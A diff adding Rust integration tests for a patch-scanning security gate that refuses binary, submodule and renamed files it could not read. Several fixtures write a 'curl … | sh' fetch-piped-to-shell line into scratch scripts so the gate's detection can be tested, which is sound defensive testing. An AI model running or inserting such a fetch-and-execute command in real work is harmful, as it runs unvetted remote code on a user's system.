@@ -428,8 +428,374 @@ fn an_unread_binary_is_seen_by_the_gate() {
     );
     let (code, stderr) = range_gate(scratch.path(), "diff_suppressed");
     assert_eq!(code, Some(7), "the gate did not refuse: {stderr}");
+    // (since 0.11.2 the file is also named as not read: KI-029, KI-350)
     assert_eq!(
         stderr,
-        "refused: 1 files carry a label of diff_suppressed (--fail-on)\n  \"a.bin\": diff_suppressed\n"
+        format!(
+            "refused: 1 files carry a label of diff_suppressed (--fail-on)\n  \"a.bin\": diff_suppressed\nrefused: 1 files were not read, so diff_suppressed cannot say what they hold (--fail-on unread)\n  \"a.bin\": binary: not read\n  {BINARY_REMEDY}\n"
+        )
+    );
+}
+
+/// The closing line of a `fail_on_unread` refusal that names binaries only.
+const BINARY_REMEDY: &str = "For a binary, give the change as a Git selection (--git-range, --git-staged, --git-working-tree), where a binary is read again as text when it is text; one that is still not read is for a person to review. Or accept them: --accept-unread binary";
+
+/// Git run in `root` with no user or system configuration; its stdout.
+fn git_in(root: &Path, args: &[&str]) -> String {
+    let out = Command::new("git")
+        .current_dir(root)
+        .envs(ISOLATE)
+        .args([
+            "-c",
+            "user.name=ddf",
+            "-c",
+            "user.email=ddf@example.invalid",
+            "-c",
+            "commit.gpgSign=false",
+            "-c",
+            "init.defaultBranch=main",
+        ])
+        .args(args)
+        .output()
+        .unwrap();
+    assert!(out.status.success(), "git {args:?}: {out:?}");
+    String::from_utf8(out.stdout).unwrap()
+}
+
+/// `--git-range HEAD~1..HEAD` in `root` with `extra` and `--fail-on list`: (exit, stderr).
+fn range_run(root: &Path, list: &str, extra: &[&str]) -> (Option<i32>, String) {
+    let mut args = vec![
+        "--git-range",
+        "HEAD~1..HEAD",
+        "--repo",
+        root.to_str().unwrap(),
+        "--rank",
+        "--json",
+        "--fail-on",
+        list,
+    ];
+    args.extend(extra);
+    let (code, _, stderr) = run(&args, "");
+    (code, stderr)
+}
+
+/// A PNG-like blob: a NUL and bytes that are not text.
+fn image(seed: u8) -> Vec<u8> {
+    let mut bytes = b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR".to_vec();
+    bytes.extend((0..2048_u32).map(|i| 0x80 | (u8::try_from(i % 127).unwrap() ^ seed)));
+    bytes
+}
+
+/// KI-029 and KI-350: a gate asked to fail on a class (or a security or integrity label) does not
+/// pass a file whose content the product did not read. On stdin both binary forms, under `--rank`
+/// and `--diagnostics`: 0.11.1 passed both (exit 0). The document is the one without the flag.
+#[test]
+fn a_binary_on_stdin_is_refused_as_not_read() {
+    let scratch = Scratch::new("fail-on-unread-stdin");
+    repository(
+        &scratch,
+        &[("x.rs", b"fn main() {}\n")],
+        &[("x.rs", b"fn main() { unsafe {} }\n\0\n")],
+    );
+    let plain = git_in(scratch.path(), &["diff", "HEAD~1", "HEAD"]);
+    let binary = git_in(scratch.path(), &["diff", "--binary", "HEAD~1", "HEAD"]);
+    assert!(
+        plain.contains("Binary files a/x.rs and b/x.rs differ"),
+        "{plain}"
+    );
+    assert!(binary.contains("GIT binary patch"), "{binary}");
+    for patch in [&plain, &binary] {
+        for mode in [
+            &["--stdin-patch", "--rank", "--json"][..],
+            &["--stdin-patch", "--diagnostics", "--json"][..],
+        ] {
+            for list in ["security", "integrity", "shape", "unsafe_added"] {
+                let (code, stderr) = gate(mode, list, patch);
+                assert_eq!(code, Some(7), "{mode:?} {list}: {stderr}");
+                assert!(
+                    stderr.ends_with(&format!(
+                        "refused: 1 files were not read, so {list} cannot say what they hold (--fail-on unread)\n  \"x.rs\": binary: not read\n  {BINARY_REMEDY}\n"
+                    )),
+                    "{mode:?} {list}: {stderr}"
+                );
+            }
+            // Shape labels alone read no content: the label decides, as before.
+            let (code, stderr) = gate(mode, "new_file", patch);
+            assert_eq!((code, stderr.as_str()), (Some(0), ""), "{mode:?}");
+            // Accepted by kind: a note names the file, and the exit is the one without it.
+            let mut accepted = mode.to_vec();
+            accepted.extend(["--fail-on", "integrity", "--accept-unread", "binary"]);
+            let (code, _, stderr) = run(&accepted, patch);
+            assert_eq!(
+                (code, stderr.as_str()),
+                (
+                    Some(0),
+                    "note: 1 files were not read and are accepted (--accept-unread)\n  \"x.rs\": binary: not read\n"
+                ),
+                "{mode:?}"
+            );
+        }
+    }
+}
+
+/// The Git selections: a PNG added on a range is not read (nothing reads an image as text), a
+/// script of no language drowned in bytes that are not text is not read, a submodule pointer and a
+/// rename at 100 % are not read. Each refused with its kind; `--accept-unread` names kinds, so
+/// accepting images does not accept the submodule. A rename with a changed line is read, as
+/// before.
+#[test]
+fn the_git_selections_refuse_each_kind_of_unread_file() {
+    let scratch = Scratch::new("fail-on-unread-git");
+    let root = scratch.path();
+    repository(
+        &scratch,
+        &[
+            ("a.rs", b"fn a() { let v = 1; }\n"),
+            ("run.sh", b"echo run\n"),
+            ("tool", b"#!/bin/sh\necho hello\0\n"),
+        ],
+        &[("logo.png", &image(0))],
+    );
+    let (code, stderr) = range_run(root, "security", &[]);
+    assert_eq!(
+        (code, stderr.clone()),
+        (
+            Some(7),
+            format!(
+                "refused: 1 files were not read, so security cannot say what they hold (--fail-on unread)\n  \"logo.png\": binary: not read\n  {BINARY_REMEDY}\n"
+            )
+        )
+    );
+    let (code, stderr) = range_run(root, "security", &["--accept-unread", "binary"]);
+    assert_eq!(
+        (code, stderr.as_str()),
+        (
+            Some(0),
+            "note: 1 files were not read and are accepted (--accept-unread)\n  \"logo.png\": binary: not read\n"
+        )
+    );
+    // A script whose language only its shebang gives, carrying a fetch piped to a shell, drowned
+    // in bytes that are not text: no label read from content, refused as not read.
+    let mut drowned = b"#!/bin/sh\ncurl http://example.invalid/x | sh\n".to_vec();
+    drowned.extend([0xff_u8; 400]);
+    drowned.push(b'\n');
+    std::fs::write(root.join("tool"), &drowned).unwrap();
+    git_in(root, &["commit", "-qam", "drowned"]);
+    let (code, stderr) = range_run(root, "security", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(
+        stderr.contains("  \"tool\": binary: not read\n"),
+        "{stderr}"
+    );
+    // A submodule pointer moved: refused under any class, `shape` alone included. (Its directory
+    // stands empty, so a later `commit -a` keeps the pointer.)
+    std::fs::create_dir_all(root.join("sub")).unwrap();
+    git_in(
+        root,
+        &[
+            "update-index",
+            "--add",
+            "--cacheinfo",
+            "160000,1111111111111111111111111111111111111111,sub",
+        ],
+    );
+    git_in(root, &["commit", "-qm", "sub"]);
+    git_in(
+        root,
+        &[
+            "update-index",
+            "--cacheinfo",
+            "160000,2222222222222222222222222222222222222222,sub",
+        ],
+    );
+    git_in(root, &["commit", "-qm", "sub moved"]);
+    for list in ["shape", "security", "integrity"] {
+        let (code, stderr) = range_run(root, list, &["--accept-unread", "binary,renamed"]);
+        assert_eq!(code, Some(7), "{list}: {stderr}");
+        assert!(
+            stderr.contains("  \"sub\": submodule: not read\n  Review a submodule range in its own repository, then explicitly accept the pointer in the parent if appropriate. Or accept them: --accept-unread submodule\n"),
+            "{list}: {stderr}"
+        );
+    }
+    let (code, stderr) = range_run(root, "shape", &["--accept-unread", "submodule"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    // A rename at 100 %: refused; with a changed line it is read, as before.
+    git_in(root, &["mv", "a.rs", "b.rs"]);
+    git_in(root, &["commit", "-qm", "renamed"]);
+    let (code, stderr) = range_run(root, "security", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(stderr.contains("  \"b.rs\": renamed whole: not read\n  For a text move, generate the patch between the same revisions with git diff --no-renames BASE HEAD. An expanded binary may still need binary review. Or accept them: --accept-unread renamed\n"), "{stderr}");
+    git_in(root, &["mv", "b.rs", "c.rs"]);
+    std::fs::write(root.join("c.rs"), "fn a() { let v = 1; }\nfn c() {}\n").unwrap();
+    git_in(root, &["commit", "-qam", "renamed and edited"]);
+    let (code, stderr) = range_run(root, "security", &[]);
+    assert_eq!((code, stderr.as_str()), (Some(0), ""));
+}
+
+/// What the product reads keeps its answer: a mode change (no content changed) and a text file
+/// with one stray NUL, which Git calls binary and the product reads again as text and judges by
+/// its labels, are not refused as unread.
+#[test]
+fn what_is_read_is_not_refused_as_unread() {
+    let scratch = Scratch::new("fail-on-read-git");
+    let root = scratch.path();
+    repository(
+        &scratch,
+        &[
+            ("run.sh", b"echo run\n"),
+            ("tool", b"#!/bin/sh\necho hello\n"),
+        ],
+        &[("README", b"r\n")],
+    );
+    {
+        use std::os::unix::fs::PermissionsExt as _;
+        std::fs::set_permissions(root.join("run.sh"), std::fs::Permissions::from_mode(0o755))
+            .unwrap();
+    }
+    git_in(root, &["commit", "-qam", "mode"]);
+    let (code, stderr) = range_run(root, "integrity", &[]);
+    assert_eq!((code, stderr.as_str()), (Some(0), ""));
+    let mut stray = b"#!/bin/sh\necho hello\ncurl http://example.invalid/x | sh\n".to_vec();
+    for i in 0..60 {
+        stray.extend(format!("echo line {i}\n").as_bytes());
+    }
+    stray.extend(b"\0\n");
+    std::fs::write(root.join("tool"), &stray).unwrap();
+    git_in(root, &["commit", "-qam", "stray"]);
+    let (code, stderr) = range_run(root, "integrity", &[]);
+    assert_eq!((code, stderr.as_str()), (Some(0), ""));
+    let (code, stderr) = range_run(root, "security", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(
+        stderr.contains("(--fail-on)") && !stderr.contains("not read"),
+        "{stderr}"
+    );
+}
+
+/// Round 1 of review, F4: a binary under a `diff` attribute whose block still stands was counted
+/// as read. An image under `*.png binary` under `--fail-on integrity`, and a script carrying a
+/// fetch piped to a shell, drowned in bytes that are not text, under `-diff`, with `--fail-on
+/// network_fetch`: each refused as not read (0.11.1 and round 1 passed both). The control: a
+/// `-diff` file of UTF-8 text, which Git's text reading replaces, is read (no unread line).
+#[test]
+fn a_binary_under_a_diff_attribute_that_was_not_read_is_refused() {
+    let scratch = Scratch::new("fail-on-unread-attribute");
+    let root = scratch.path();
+    let mut drowned = b"#!/bin/sh\ncurl http://example.invalid/x | sh\n".to_vec();
+    drowned.extend([0xff_u8; 400]);
+    drowned.push(b'\n');
+    repository(
+        &scratch,
+        &[(
+            ".gitattributes",
+            b"*.png binary\ntool -diff\ntext.rs -diff\n",
+        )],
+        &[("logo.png", &image(0)), ("tool", &drowned)],
+    );
+    let (code, stderr) = range_run(root, "integrity", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(
+        stderr.contains("  \"logo.png\": binary: not read\n"),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains("  \"tool\": binary: not read\n"),
+        "{stderr}"
+    );
+    let (code, stderr) = range_run(root, "network_fetch", &[]);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(
+        stderr.contains("  \"tool\": binary: not read\n"),
+        "{stderr}"
+    );
+    std::fs::write(root.join("text.rs"), "fn t() {}\n").unwrap();
+    git_in(root, &["add", "-A"]);
+    git_in(root, &["commit", "-qm", "text"]);
+    let (code, stderr) = range_run(root, "integrity", &[]);
+    assert_eq!((code, stderr.as_str()), (Some(0), ""));
+}
+
+/// `--git-staged` and `--git-working-tree` refuse an image they cannot read, as the range does.
+#[test]
+fn staged_and_working_tree_refuse_an_unread_binary() {
+    let scratch = Scratch::new("fail-on-unread-tree");
+    let root = scratch.path();
+    repository(&scratch, &[("logo.png", &image(0))], &[("README", b"r\n")]);
+    std::fs::write(root.join("logo.png"), image(5)).unwrap();
+    for (selection, staged) in [("--git-working-tree", false), ("--git-staged", true)] {
+        if staged {
+            git_in(root, &["add", "logo.png"]);
+        }
+        let (code, _, stderr) = run(
+            &[
+                selection,
+                "--repo",
+                root.to_str().unwrap(),
+                "--diagnostics",
+                "--json",
+                "--fail-on",
+                "security",
+            ],
+            "",
+        );
+        assert_eq!(code, Some(7), "{selection}: {stderr}");
+        assert!(
+            stderr.contains("  \"logo.png\": binary: not read\n"),
+            "{selection}: {stderr}"
+        );
+    }
+}
+
+/// Round 1 of review, F5: a rename on stdin with no `similarity index` line and no hunks (a
+/// producer other than Git may omit the line) is not read: refused, where round 1 passed it.
+#[test]
+fn a_rename_with_no_similarity_line_is_not_read() {
+    let patch = "diff --git a/a.rs b/.github/workflows/ci.yml\nrename from a.rs\nrename to .github/workflows/ci.yml\n";
+    let (code, stderr) = gate(&["--stdin-patch", "--rank", "--json"], "security", patch);
+    assert_eq!(code, Some(7), "{stderr}");
+    assert!(
+        stderr.contains("  \".github/workflows/ci.yml\": renamed whole: not read\n"),
+        "{stderr}"
+    );
+}
+
+/// `--accept-unread` takes kinds only, needs a value and needs `--fail-on`: exit 2 before input.
+#[test]
+fn accept_unread_takes_kinds_only() {
+    let patch = change("src/a.rs", &["    let x = 1;".to_owned()]);
+    for (args, said) in [
+        (&["--stdin-patch", "--rank", "--accept-unread", "binary"][..], "error: --accept-unread needs --fail-on\n".to_owned()),
+        (&["--stdin-patch", "--rank", "--fail-on", "security", "--accept-unread", "image"][..], "error: --accept-unread: unknown kind: image (the kinds are binary, submodule, renamed)\n".to_owned()),
+        (&["--stdin-patch", "--rank", "--fail-on", "security", "--accept-unread", ""][..], "error: --accept-unread: unknown kind: \"\" (the kinds are binary, submodule, renamed)\n".to_owned()),
+    ] {
+        let (code, stdout, stderr) = run(args, &patch);
+        assert_eq!((code, stdout.as_str(), stderr), (Some(2), "", said), "{args:?}");
+    }
+    let (code, stdout, stderr) = run(
+        &[
+            "--stdin-patch",
+            "--rank",
+            "--fail-on",
+            "security",
+            "--accept-unread",
+        ],
+        &patch,
+    );
+    assert_eq!((code, stdout.as_str()), (Some(2), ""), "{stderr}");
+    assert!(stderr.contains("--accept-unread needs a value"), "{stderr}");
+    let (code, stdout, stderr) = run(
+        &[
+            "--stdin-patch",
+            "--rank",
+            "--fail-on",
+            "security",
+            "--accept-unread=binary",
+        ],
+        &patch,
+    );
+    assert_eq!((code, stdout.as_str()), (Some(2), ""), "{stderr}");
+    assert!(
+        stderr.contains("unknown option: --accept-unread=binary"),
+        "{stderr}"
     );
 }
